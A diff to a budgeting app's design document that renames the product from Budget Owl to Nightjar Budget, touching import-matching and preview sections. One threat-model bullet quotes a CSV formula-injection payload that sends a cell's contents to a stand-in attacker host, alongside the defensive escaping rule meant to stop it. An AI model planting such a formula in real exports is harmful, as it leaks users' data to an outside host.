@@ -496,7 +496,7 @@ of them, before committing.
 ### 9a. A balance correction is never a match (#133)
 
 *Correct balance* records a marked row (`transactions.balance_correction`, ADR-0065) for the gap
-between Budget Owl and the bank. The statement the person is correcting against is often the very
+between Nightjar Budget and the bank. The statement the person is correcting against is often the very
 file they import next, so the correction must not be mistaken for one of its lines: the
 "looks already recorded" check (`findInAccountBetween`) and the pairing candidates
 (`findUnpairedBetween`) leave it out. A statement line with the same date and amount as a correction
@@ -1171,7 +1171,7 @@ line in an `aria-live` region says when the preview is being recomputed.
 **Step 3: preview.** A summary card: "409 new · 3 already imported · 2 look like ones you typed ·
 1 couldn't be read", money in and money out (each through `I18nService.formatMoney` from the API's
 string; **no amount is parsed in the client**, ADR-0006), the date range, and for OFX "Your bank
-says the balance is X; after this import Budget Owl will say Y", with the difference called out if
+says the balance is X; after this import Nightjar Budget will say Y", with the difference called out if
 there is one. If `accountHint` is `DIFFERS`, a warning that names the selected account's `•1234`
 and says the file looks like it belongs to a different one. Then the attention list, where each
 suspected row has a checkbox whose label names the row ("Include 3 Aug, Blue Bottle, −$3.50") and
@@ -1404,7 +1404,7 @@ background job, because parsing happens inside the request.
   each payee renders in its own `dir="auto"` element. **Test:** the normaliser unit test, and a UI
   fixture row.
 - *A payee of `=HYPERLINK("https://evil.example/?"&A1,"refund")` is harmless here and becomes live
-  the day Budget Owl exports a CSV that the household opens in a spreadsheet.* **There is no export
+  the day Nightjar Budget exports a CSV that the household opens in a spreadsheet.* **There is no export
   today:** no CSV writer exists in `backend/src/main` or `frontend/src` as of 2026-11-25. **Control,
   recorded for whoever builds the first export:** every exported **text** cell that begins with `=`
   `+` `-` `@`, tab, CR or their full-width forms is prefixed with `'`, and every field is quoted.
